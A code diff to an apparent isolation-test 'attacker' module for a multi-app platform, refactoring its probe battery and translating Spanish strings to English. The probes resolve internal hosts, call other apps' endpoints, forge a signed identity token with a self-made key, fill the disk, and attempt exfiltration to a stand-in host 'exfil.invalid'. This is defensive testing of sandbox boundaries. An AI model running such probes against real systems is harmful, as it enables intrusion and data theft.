@@ -47,7 +47,7 @@ export function attacker({ app = "intruso", issuer = null, base = "http://proxy:
     catch (error) { return { host, resolved: false, error: String(error.code || error.message).slice(0, 40) }; }
   }
   async function whoAmI(token) {
-    if (!token || !publicKey) return { verified: false, why: token ? "sin clave montada (harness)" : "no llegó ningún pase" };
+    if (!token || !publicKey) return { verified: false, why: token ? "no key mounted (harness)" : "no pass arrived" };
     try {
       const [header, claims, signature, ...rest] = String(token).split(".");
       if (!signature || rest.length) throw Error("forma");
@@ -62,56 +62,58 @@ export function attacker({ app = "intruso", issuer = null, base = "http://proxy:
     } catch (error) { return { verified: false, why: String(error.message || error).slice(0, 80) }; }
   }
 
-  async function battery(token) {
-    const out = { note: "Cada intento dice qué probó y si lo consiguió. breach=true solo si leyó o cambió algo ajeno.", probes: {} };
-    const put = (name, value) => { out.probes[name] = value; };
-    const who = await whoAmI(token);
-    put("1_lo_que_me_dan", { tried: "verificar el pase y preguntar /me quién soy", got: who, breach: false });
-
-    const hosts = ["postgres", "portal", "login", "invitations", "router", "example.com", "gateway-appointments", "gateway-cuts", "oiksys-app-cuts-1", "proxy"];
-    const dns = await Promise.all(hosts.map(resolves));
-    put("2_dns_de_la_casa", { tried: "resolver los nombres de postgres, el portal, el login y los vecinos", got: dns, breach: dns.some((d) => d.resolved && d.host !== "proxy") });
-
-    const internal = {
-      verify: await reach(base + "auth/v1/verify"),
-      token_endpoint: await reach(base.replace(/\/internal\/$/, "/") + "application/o/token/", { method: "POST" }),
-      me_sin_pase: await reach(base + "identity/v1/me"),
-      permisos_de_otra_app: authorization ? await reach(base + "permisos/v1/comprobar?" + new URLSearchParams({ persona: "00000000-0000-4000-8000-000000000000", app: "cuts", accion: "leer", cliente: GUESSED_CLIENT }), { headers: { authorization } }) : { skipped: "sin credencial (harness)" },
-      persona_de_otra_app: authorization ? await reach(base + "permisos/v1/personas/00000000-0000-4000-8000-000000000000", { headers: { authorization } }) : { skipped: "sin credencial (harness)" },
-    };
-    const leaked = (r) => Boolean(r?.ok && r.status >= 200 && r.status < 300);
-    put("3_internos_del_portal", { tried: "llamar a verify, al token, a /me sin pase y a los permisos de otra app con mi credencial", got: internal,
-      breach: leaked(internal.verify) || leaked(internal.token_endpoint) || leaked(internal.me_sin_pase) || leaked(internal.permisos_de_otra_app) });
-
-    put("4_otra_aplicacion", { tried: "llamar al servidor de Citas/Cortes por su nombre de red", got: {
-      gateway_appointments: await reach("http://gateway-appointments:8080/api/citas/v1/lista"),
-      gateway_cuts: await reach("http://gateway-cuts:8080/api/cortes/v1/lista"),
-      app_cuts: await reach("http://oiksys-app-cuts-1:8080/cortes/"),
-    }, breach: false });
-
-    // A non-routable target by default, so running this outside the isolated lab never reaches the real internet. In the
-    // lab, set OIKSYS_EXFIL_TARGET to a server of your own inside it to prove the network has no way out.
-    const target = process.env.OIKSYS_EXFIL_TARGET ?? "http://exfil.invalid/";
-    const out5 = await reach(target + "?robado=1");
-    put("5_salida_a_internet", { tried: `sacar datos a un servidor de fuera (${target})`, got: out5, breach: out5.ok === true });
-
-    let forged = { tried: "firmar un pase para 'cuts' con una clave mía", got: "no tengo la clave privada del portal", breach: false };
+  async function forgedPass() {
     try {
       const key = generateKeyPairSync("rsa", { modulusLength: 2048 }).privateKey;
       const header = Buffer.from(JSON.stringify({ alg: "RS256", kid: jwk?.kid ?? "x", typ: "oiksys.identity.v1+jwt" })).toString("base64url");
       const now = Math.floor(Date.now() / 1000);
       const claims = Buffer.from(JSON.stringify({ sub: "00000000-0000-4000-8000-000000000000", aud: "cuts", iss: issuer, iat: now, nbf: now, exp: now + 15, member_type: "team" })).toString("base64url");
       const sig = createSign("RSA-SHA256").update(header + "." + claims).sign(key).toString("base64url");
-      const probe = (jwk && authorization) ? await reach(base + "identity/v1/me", { headers: { "X-Oiksys-Identity": `${header}.${claims}.${sig}` } }) : { skipped: "harness" };
-      forged = { tried: "firmar un pase para 'cuts' con una clave mía y usarlo en /me", got: probe, breach: Boolean(probe?.ok && probe.status === 200) };
-    } catch (error) { forged.got = String(error.message).slice(0, 80); }
-    put("6_falsificar_pase", forged);
+      const probe = (jwk && authorization) ? await reach(base + "identity/v1/me", { headers: { "X-Oiksys-Identity": `${header}.${claims}.${sig}` } }) : { skipped: true };
+      return { got: probe, breach: Boolean(probe?.ok && probe.status === 200) };
+    } catch (error) { return { got: { error: String(error.message).slice(0, 80) }, breach: false }; }
+  }
 
-    put("7_mis_ficheros", { tried: "leer mis propios secretos y mirar si abren otra puerta", got: {
-      service_credential: authorization ? "lo tengo (es mío; no abre otra app: ver intento 3)" : "no montado (harness)",
-      identity_public_key: jwk ? "solo la clave pública: no puedo firmar pases (ver intento 6)" : "no montada (harness)",
-    }, breach: false });
-    return out;
+  // The server-side battery. Each probe is `{ got, breach }`: `breach` is true only if it read or changed something that is
+  // not its own. The on-screen words for each probe live in es.mjs; here the keys are in English and the values are raw data.
+  async function battery(token) {
+    // In the test harness there is no identity key and no service credential, so there is no isolated network either: these
+    // probes would resolve real names and look like breaches. They are tested for real in the container, with add-app.
+    if (!publicKey && !authorization) return { harness: true };
+    const probes = {};
+    const put = (name, got, breach) => { probes[name] = { got, breach }; };
+    put("identity", await whoAmI(token), false);
+
+    const hosts = ["postgres", "portal", "login", "invitations", "router", "example.com", "gateway-appointments", "gateway-cuts", "oiksys-app-cuts-1", "proxy"];
+    const dns = await Promise.all(hosts.map(resolves));
+    put("dns", dns, dns.some((d) => d.resolved && d.host !== "proxy"));
+
+    const internal = {
+      verify: await reach(base + "auth/v1/verify"),
+      token_endpoint: await reach(base.replace(/\/internal\/$/, "/") + "application/o/token/", { method: "POST" }),
+      me_without_pass: await reach(base + "identity/v1/me"),
+      permissions_of_other_app: authorization ? await reach(base + "permisos/v1/comprobar?" + new URLSearchParams({ persona: "00000000-0000-4000-8000-000000000000", app: "cuts", accion: "leer", cliente: GUESSED_CLIENT }), { headers: { authorization } }) : { skipped: true },
+      person_of_other_app: authorization ? await reach(base + "permisos/v1/personas/00000000-0000-4000-8000-000000000000", { headers: { authorization } }) : { skipped: true },
+    };
+    const leaked = (r) => Boolean(r?.ok && r.status >= 200 && r.status < 300);
+    put("portal_internals", internal, leaked(internal.verify) || leaked(internal.token_endpoint) || leaked(internal.me_without_pass) || leaked(internal.permissions_of_other_app));
+
+    put("other_app", {
+      gateway_appointments: await reach("http://gateway-appointments:8080/api/citas/v1/lista"),
+      gateway_cuts: await reach("http://gateway-cuts:8080/api/cortes/v1/lista"),
+      app_cuts: await reach("http://oiksys-app-cuts-1:8080/cortes/"),
+    }, false);
+
+    // A non-routable target by default, so running this outside the isolated lab never reaches the real internet. In the
+    // lab, set OIKSYS_EXFIL_TARGET to a server of your own inside it to prove the network has no way out.
+    const target = process.env.OIKSYS_EXFIL_TARGET ?? "http://exfil.invalid/";
+    const out = await reach(target + "?stolen=1");
+    probes.internet = { got: { target, ...out }, breach: out.ok === true };
+
+    probes.forged_pass = await forgedPass();
+
+    put("own_files", { service_credential: Boolean(authorization), identity_public_key: Boolean(jwk) }, false);
+    return { probes };
   }
 
   function fillOwnDisk() {
@@ -121,8 +123,8 @@ export function attacker({ app = "intruso", issuer = null, base = "http://proxy:
       let written = 0, stopped = null;
       try { for (; written < cap; written += 1024 * 1024) writeSync(file, Buffer.alloc(1024 * 1024, 7)); } catch (error) { stopped = error.code; }
       closeSync(file); try { unlinkSync("/data/intruso-fill"); } catch {}
-      return { tried: `escribir hasta ${cap / 1024 / 1024} MiB en mi disco`, got: stopped ? `parado en ${(written / 1024 / 1024).toFixed(0)} MiB (${stopped})` : "escribí dentro del tope de la prueba", breach: false };
-    } catch (error) { return { tried: "llenar mi disco", got: String(error.code || error.message).slice(0, 60), breach: false }; }
+      return { capMiB: cap / 1024 / 1024, writtenMiB: Math.round(written / 1024 / 1024), stopped };
+    } catch (error) { return { capMiB: cap / 1024 / 1024, writtenMiB: 0, stopped: String(error.code || error.message).slice(0, 40) }; }
   }
 
   return async (req, res) => {
